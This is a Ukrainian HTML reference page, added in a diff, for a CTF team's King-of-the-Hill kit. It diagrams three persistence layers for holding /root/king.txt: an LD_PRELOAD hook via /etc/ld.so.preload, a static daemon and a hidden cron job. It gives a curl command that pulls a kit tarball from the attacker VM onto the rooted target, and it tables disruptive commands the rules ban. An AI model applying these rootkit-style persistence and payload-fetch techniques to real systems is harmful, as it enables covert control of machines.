@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>mohyla · KotH kit — візуальний довідник</title>
+<style>
+  :root{
+    --bg:#0e1116; --fg:#e6e9ef; --muted:#8b95a5; --border:#232a35;
+    --surface:#161b23; --accent:#4da3ff; --success:#3fb950; --warning:#d29922;
+    --error:#f85149; --c1:#4da3ff; --c2:#3fb950; --c3:#a371f7; --c4:#d29922;
+  }
+  @media (prefers-color-scheme: light){
+    :root{ --bg:#fbfcfd; --fg:#1c2128; --muted:#5b6472; --border:#d8dee4;
+           --surface:#f2f5f8; --accent:#0969da; --success:#1a7f37;
+           --warning:#9a6700; --error:#cf222e; }
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--fg);
+       font:15px/1.6 ui-sans-serif,system-ui,-apple-system,"Segoe UI",sans-serif}
+  .wrap{max-width:1080px;margin:0 auto;padding:32px 20px 80px}
+  h1{font-size:26px;margin:0 0 4px;letter-spacing:-.02em}
+  h2{font-size:17px;margin:40px 0 12px;padding-bottom:8px;
+     border-bottom:1px solid var(--border);letter-spacing:-.01em}
+  h3{font-size:14px;margin:22px 0 8px;color:var(--muted);
+     text-transform:uppercase;letter-spacing:.06em;font-weight:600}
+  .sub{color:var(--muted);margin:0 0 24px;font-size:14px}
+  code,kbd{font:13px/1.5 ui-monospace,SFMono-Regular,"SF Mono",Consolas,monospace;
+       background:var(--surface);border:1px solid var(--border);
+       padding:1px 5px;border-radius:4px}
+  pre{background:var(--surface);border:1px solid var(--border);border-radius:8px;
+      padding:12px 14px;overflow-x:auto;font-size:13px;line-height:1.55}
+  pre code{background:none;border:0;padding:0}
+  table{width:100%;border-collapse:collapse;font-size:13.5px;margin:8px 0}
+  th,td{text-align:left;padding:7px 10px;border-bottom:1px solid var(--border);
+        vertical-align:top}
+  th{color:var(--muted);font-weight:600;font-size:12px;
+     text-transform:uppercase;letter-spacing:.04em}
+  tbody tr:hover{background:var(--surface)}
+  .ok{color:var(--success)} .warn{color:var(--warning)} .bad{color:var(--error)}
+  .tag{display:inline-block;font-size:11px;padding:1px 7px;border-radius:99px;
+       border:1px solid var(--border);color:var(--muted);white-space:nowrap}
+  .tag.ok{border-color:var(--success);color:var(--success)}
+  .tag.bad{border-color:var(--error);color:var(--error)}
+  .tag.warn{border-color:var(--warning);color:var(--warning)}
+  .grid{display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(230px,1fr))}
+  .card{background:var(--surface);border:1px solid var(--border);
+        border-radius:10px;padding:14px 16px}
+  .card h4{margin:0 0 6px;font-size:14px}
+  .card p{margin:0;color:var(--muted);font-size:13px}
+  figure{margin:0;padding:18px;background:var(--surface);
+         border:1px solid var(--border);border-radius:10px;overflow-x:auto}
+  figcaption{color:var(--muted);font-size:12.5px;margin-top:12px;text-align:center}
+  svg{display:block;margin:0 auto;max-width:100%;height:auto}
+  .legend{display:flex;gap:18px;flex-wrap:wrap;justify-content:center;
+          margin-top:12px;font-size:12.5px;color:var(--muted)}
+  .legend i{display:inline-block;width:10px;height:10px;border-radius:3px;
+            margin-right:6px;vertical-align:middle}
+  ul{padding-left:20px} li{margin:4px 0}
+  .kbd-row{display:flex;gap:8px;flex-wrap:wrap;margin:8px 0}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<h1>mohyla · KotH kit</h1>
+<p class="sub">BEST CTF '26, Львів · 5 етапів × 1 год · 3 команди на одній машині ·
+ціль: root і <code>/root/king.txt</code></p>
+
+<h2>1. Архітектура: хто кого тримає</h2>
+
+<figure>
+<svg viewBox="0 0 980 500" role="img" aria-label="Схема kit: Kali, цільова машина, шари захисту гори">
+  <defs>
+    <marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="var(--muted)"/>
+    </marker>
+    <marker id="arA" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="var(--accent)"/>
+    </marker>
+  </defs>
+
+  <!-- Kali -->
+  <rect x="14" y="150" width="176" height="182" rx="10" fill="none" stroke="var(--border)" stroke-width="2"/>
+  <text x="102" y="176" text-anchor="middle" fill="var(--fg)" font-size="14" font-weight="600">Kali VM</text>
+  <text x="102" y="196" text-anchor="middle" fill="var(--muted)" font-size="11.5">10.8.&lt;G&gt;.x</text>
+  <text x="30" y="224" fill="var(--muted)" font-size="11.5">kothscan.sh</text>
+  <text x="30" y="244" fill="var(--muted)" font-size="11.5">summarize.sh</text>
+  <text x="30" y="264" fill="var(--muted)" font-size="11.5">push.sh</text>
+  <text x="30" y="284" fill="var(--muted)" font-size="11.5">exploit / PwnKit</text>
+  <text x="30" y="304" fill="var(--muted)" font-size="11.5">static tools</text>
+
+  <!-- arrow to target -->
+  <line x1="194" y1="240" x2="252" y2="240" stroke="var(--muted)" stroke-width="1.6" marker-end="url(#ar)"/>
+  <text x="223" y="230" text-anchor="middle" fill="var(--muted)" font-size="10.5">ssh/nc</text>
+
+  <!-- target box -->
+  <rect x="256" y="34" width="700" height="432" rx="12" fill="none" stroke="var(--accent)" stroke-width="2"/>
+  <text x="276" y="58" fill="var(--accent)" font-size="13" font-weight="600">ціль 10.0.&lt;G&gt;0.10 — спільна машина, 3 команди</text>
+
+  <!-- layer 1: preload -->
+  <rect x="276" y="74" width="660" height="62" rx="8" fill="var(--surface)" stroke="var(--border)"/>
+  <text x="292" y="96" fill="var(--fg)" font-size="12.5" font-weight="600">шар 1 · kingguard.so через /etc/ld.so.preload</text>
+  <text x="292" y="116" fill="var(--muted)" font-size="11.5">перехоплює write · rm · mv · ln · mount · truncate · chattr у кожному динамічному процесі</text>
+  <text x="292" y="130" fill="var(--muted)" font-size="11">читання не підробляє — скоринг бачить справжній inode/mtime</text>
+
+  <!-- layer 2: kingd -->
+  <rect x="276" y="148" width="660" height="62" rx="8" fill="var(--surface)" stroke="var(--border)"/>
+  <text x="292" y="170" fill="var(--fg)" font-size="12.5" font-weight="600">шар 2 · kingd (static) — inotify + poll, 3–7 мс</text>
+  <text x="292" y="190" fill="var(--muted)" font-size="11.5">umount2 чужих bind-mount'ів · чистка FS_IMMUTABLE|APPEND · перезапис тегу · fsync</text>
+  <text x="292" y="204" fill="var(--muted)" font-size="11">статичний ⇒ не вантажить preload ⇒ чужий руткіт його не бачить</text>
+
+  <!-- layer 3: cron -->
+  <rect x="276" y="222" width="660" height="46" rx="8" fill="var(--surface)" stroke="var(--border)"/>
+  <text x="292" y="243" fill="var(--fg)" font-size="12.5" font-weight="600">шар 3 · /etc/cron.d/.kc — kingd --once щохвилини</text>
+  <text x="292" y="260" fill="var(--muted)" font-size="11.5">страховка, якщо демона вбили або машина щойно піднялась</text>
+
+  <!-- king.txt -->
+  <rect x="276" y="282" width="330" height="66" rx="8" fill="none" stroke="var(--success)" stroke-width="2"/>
+  <text x="292" y="306" fill="var(--success)" font-size="13" font-weight="600">/root/king.txt</text>
+  <text x="292" y="326" fill="var(--fg)" font-size="13.5" font-family="ui-monospace,monospace">mohyla</text>
+  <text x="292" y="341" fill="var(--muted)" font-size="11">0644 root:root · +i +a · читається платформою</text>
+
+  <!-- monitoring -->
+  <rect x="620" y="282" width="316" height="66" rx="8" fill="none" stroke="var(--border)" stroke-width="1.6" stroke-dasharray="5 4"/>
+  <text x="636" y="304" fill="var(--fg)" font-size="12.5" font-weight="600">kothmon.sh · дашборд</text>
+  <text x="636" y="322" fill="var(--muted)" font-size="11">king · who · net · proc · hidden</text>
+  <text x="636" y="338" fill="var(--muted)" font-size="11">tamper · auth · mounts · loot · flags</text>
+
+  <!-- static tools -->
+  <rect x="276" y="366" width="660" height="54" rx="8" fill="none" stroke="var(--border)" stroke-width="1.4"/>
+  <text x="292" y="386" fill="var(--fg)" font-size="12.5" font-weight="600">статичний набір для зараженої машини</text>
+  <text x="292" y="406" fill="var(--muted)" font-size="11.5">kgremove — зняти чужий preload · procscan — PID-и повз hooked ps · kingd --status — справжні прапорці</text>
+
+  <!-- deploy arrow -->
+  <path d="M194,300 L232,300 L232,404 L272,404" fill="none" stroke="var(--accent)"
+        stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#arA)"/>
+  <text x="210" y="356" fill="var(--accent)" font-size="10.5">deploy.sh</text>
+
+  <!-- write path labels -->
+  <text x="640" y="250" fill="var(--error)" font-size="11">↓ чужий write</text>
+  <text x="640" y="300" fill="var(--success)" font-size="11">→ вміст наш</text>
+</svg>
+<div class="legend">
+  <span><i style="background:var(--accent)"></i>наш контроль</span>
+  <span><i style="background:var(--success)"></i>те, що читає скоринг</span>
+  <span><i style="background:var(--muted)"></i>спостереження</span>
+</div>
+<figcaption>Три незалежні шари: якщо суперник обійшов preload — його ловить демон; якщо вбив демона — його ловить cron.</figcaption>
+</figure>
+
+<h2>2. Таймлайн етапу (60 хв)</h2>
+<figure>
+<svg viewBox="0 0 980 250" role="img" aria-label="Таймлайн 60-хвилинного етапу">
+  <!-- segments: x proportional to minutes (0 min -> 30, 60 min -> 950) -->
+  <g opacity=".9">
+    <rect x="30"  y="86" width="17"  height="26" rx="3" fill="var(--error)"/>
+    <rect x="49"  y="86" width="29"  height="26" rx="3" fill="var(--warning)"/>
+    <rect x="80"  y="86" width="17"  height="26" rx="3" fill="var(--accent)"/>
+    <rect x="99"  y="86" width="31"  height="26" rx="3" fill="var(--accent)" opacity=".6"/>
+    <rect x="132" y="86" width="382" height="26" rx="3" fill="var(--success)"/>
+    <rect x="516" y="86" width="204" height="26" rx="3" fill="var(--c3)" opacity=".8"/>
+    <rect x="722" y="86" width="228" height="26" rx="3" fill="var(--muted)" opacity=".45"/>
+  </g>
+
+  <!-- numbered markers over the narrow segments -->
+  <g font-size="11" font-weight="700" text-anchor="middle" fill="var(--bg)">
+    <text x="38.5" y="104">1</text>
+    <text x="63.5" y="104">2</text>
+    <text x="88.5" y="104">3</text>
+    <text x="114"  y="104">4</text>
+  </g>
+  <g font-size="11.5" fill="var(--fg)" text-anchor="middle">
+    <text x="323" y="104">5 · тримати гору</text>
+    <text x="618" y="104">6 · патчити</text>
+    <text x="836" y="104">7 · фіксувати</text>
+  </g>
+
+  <g font-size="10.5" fill="var(--muted)" text-anchor="middle">
+    <text x="30"  y="136">0</text>
+    <text x="107" y="136">5</text>
+    <text x="184" y="136">10</text>
+    <text x="337" y="136">20</text>
+    <text x="490" y="136">30</text>
+    <text x="643" y="136">40</text>
+    <text x="797" y="136">50</text>
+    <text x="950" y="136">60 хв</text>
+  </g>
+
+  <!-- legend for the numbered marks -->
+  <g font-size="11.5" fill="var(--muted)">
+    <text x="30" y="176"><tspan fill="var(--error)" font-weight="700">1</tspan> зайти (0–2) · <tspan fill="var(--warning)" font-weight="700">2</tspan> root (2–5) · <tspan fill="var(--accent)" font-weight="700">3</tspan> гора (5–7) · <tspan fill="var(--accent)" font-weight="700">4</tspan> закріпити (7–10)</text>
+    <text x="30" y="198"><tspan fill="var(--success)" font-weight="700">5</tspan> kothmon + вибивання (10–40) · <tspan fill="var(--c3)" font-weight="700">6</tspan> PATCH.md (40–55) · <tspan fill="var(--fg)" font-weight="700">7</tspan> скрін + лог + нотатка (55–60)</text>
+    <text x="30" y="226" fill="var(--fg)">Гора важить більше, ніж ще один сканер: 30 хв утримання &gt; 30 хв пошуку другої дірки.</text>
+  </g>
+</svg>
+</figure>
+
+<h2>3. Три шари захисту гори</h2>
+
+<div class="grid">
+  <div class="card">
+    <h4>kingguard.so <span class="tag ok">LD_PRELOAD</span></h4>
+    <p>Питання «хто пише» вирішується до того, як запис дійде до диска. Віддає <code>O_RDONLY</code> fd — чужий write падає з <code>EBADF</code>.</p>
+  </div>
+  <div class="card">
+    <h4>kingd <span class="tag ok">static</span></h4>
+    <p>Питання «що на диску» вирішується після. Не залежить від libc, тому працює навіть коли всі утиліти підмінені.</p>
+  </div>
+  <div class="card">
+    <h4>cron <span class="tag warn">страховка</span></h4>
+    <p>Питання «а якщо все вбили» вирішується щохвилини. Один рядок, нуль залежностей.</p>
+  </div>
+</div>
+
+<h2>4. Що суперник робить → що стається</h2>
+<table>
+<thead><tr><th>Спроба</th><th>Результат</th><th>Хто ловить</th></tr></thead>
+<tbody>
+<tr><td><code>echo x &gt; /root/king.txt</code></td><td class="ok">tag переписано нашим, fd read-only</td><td>kingguard.so</td></tr>
+<tr><td><code>chattr -i king.txt</code></td><td class="ok">прапорці повертаються примусово</td><td>ioctl-хук</td></tr>
+<tr><td><code>rm / mv / ln king.txt</code></td><td class="ok">EPERM</td><td>kingguard.so</td></tr>
+<tr><td><code>mount -o bind … king.txt</code></td><td class="ok">фальшивий успіх, потім <code>umount2</code></td><td>хук + kingd</td></tr>
+<tr><td><code>truncate -s0</code></td><td class="ok">EPERM, вміст відновлено</td><td>kingguard.so</td></tr>
+<tr><td><code>chmod / chown</code></td><td class="ok">примусово 0644 root:root</td><td>kingguard.so</td></tr>
+<tr><td>підміна <code>/usr/bin/lsattr</code></td><td class="warn">монітор не вірить <code>lsattr</code>, питає kingd</td><td>kothmon.sh</td></tr>
+<tr><td>LD_PRELOAD-руткіт конкурента</td><td class="ok"><code>kgremove</code> + <code>procscan</code> (static)</td><td>static tools</td></tr>
+<tr><td>статика проти нашої гори</td><td class="bad">обходить preload — ловить kingd + cron</td><td>шар 2 і 3</td></tr>
+</tbody>
+</table>
+
+<h2>5. Швидкий старт</h2>
+
+<h3>На цілі (після root)</h3>
+<pre><code>mkdir -p /root/.kc &amp;&amp; tar -C /root/.kc -xzf - &lt; &lt;(curl -s http://10.8.&lt;G&gt;.x:8080/kit.tgz)
+cd /root/.kc &amp;&amp; bash deploy.sh          # тег за замовчуванням: mohyla
+/root/.kc/kingd --status                # exit 0 = гора наша
+/root/.kc/kothmon.sh -t mohyla          # дашборд</code></pre>
+
+<h3>Відкат</h3>
+<pre><code>/root/.kc/kgremove --purge              # зняти preload (статичний, інакше не вийде)
+kill $(cat /dev/shm/.kc.pid) 2&gt;/dev/null
+rm -rf /root/.kc /etc/cron.d/.kc
+chattr -i -a /root/king.txt</code></pre>
+
+<h3>Windows</h3>
+<pre><code>.\kothmon.ps1 -Mode hold -Tag mohyla -Path C:\king.txt
+.\kothmon.ps1 -Mode hold -Undo -Path C:\king.txt</code></pre>
+
+<h2>6. Межа: що дозволено, що бан</h2>
+<table>
+<thead><tr><th>Дія</th><th>Статус</th><th>Правило</th></tr></thead>
+<tbody>
+<tr><td><code>chattr +i</code> / bind-mount ro на king.txt</td><td><span class="tag ok">дозволено</span></td><td>3.3 — файл читається</td></tr>
+<tr><td><code>chmod 000</code>, deny-ACE на читання</td><td><span class="tag bad">бан</span></td><td>ламає нарахування всім</td></tr>
+<tr><td>одноразовий <code>pkill -KILL -t pts/N</code></td><td><span class="tag warn">сіра зона</span></td><td>3.3 — «з мірою»</td></tr>
+<tr><td><code>while true; do pkill; done</code></td><td><span class="tag bad">бан</span></td><td>3.3 / 3.5 — DoS</td></tr>
+<tr><td><code>cat /dev/urandom &gt; /dev/pts/N</code></td><td><span class="tag bad">бан</span></td><td>3.3</td></tr>
+<tr><td><code>iptables -A … -j DROP</code></td><td><span class="tag bad">бан</span></td><td>3.3 пряма заборона</td></tr>
+<tr><td>прибрати чужий authorized_keys / cron / SUID</td><td><span class="tag ok">дозволено</span></td><td>3.3 — патчинг свого хоста</td></tr>
+<tr><td>патч власного веб-додатку</td><td><span class="tag ok">заохочується</span></td><td>3.3</td></tr>
+<tr><td>скан чужих <code>10.0.&lt;інші&gt;0.10</code></td><td><span class="tag bad">бан</span></td><td>3.2 / 3.4</td></tr>
+<tr><td>AI-асистент під час етапу</td><td><span class="tag bad">бан</span></td><td>3.6 — 30% балів</td></tr>
+</tbody>
+</table>
+
+<h2>7. Файли</h2>
+<table>
+<thead><tr><th>Файл</th><th>Роль</th><th>static</th></tr></thead>
+<tbody>
+<tr><td><code>kingd</code></td><td>демон-утримувач гори</td><td class="ok">так</td></tr>
+<tr><td><code>kingguard.so</code></td><td>LD_PRELOAD-перехоплювач</td><td class="warn">ні (за визначенням)</td></tr>
+<tr><td><code>kgremove</code></td><td>зняти чужий preload</td><td class="ok">так</td></tr>
+<tr><td><code>procscan</code></td><td>PID-и повз захуканий ps</td><td class="ok">так</td></tr>
+<tr><td><code>kothmon.sh</code></td><td>дашборд Linux</td><td>—</td></tr>
+<tr><td><code>kothmon.ps1</code></td><td>дашборд + hold Windows</td><td>—</td></tr>
+<tr><td><code>deploy.sh</code></td><td>встановлення / відкат</td><td>—</td></tr>
+<tr><td><code>kothscan.sh</code> + <code>summarize.sh</code></td><td>скан цілі + тріаж</td><td>—</td></tr>
+<tr><td><code>push.sh</code></td><td>доставка на Kali</td><td>—</td></tr>
+</tbody>
+</table>
+
+<p class="sub" style="margin-top:32px">
+  Повна документація: <code>README.md</code> · <code>CHANGELOG.md</code> ·
+  <code>docs/PLAYBOOK.md</code> · <code>docs/PRIVESC-LINUX.md</code> ·
+  <code>docs/RULES-MAP.md</code>
+</p>
+
+</div>
+</body>
+</html>
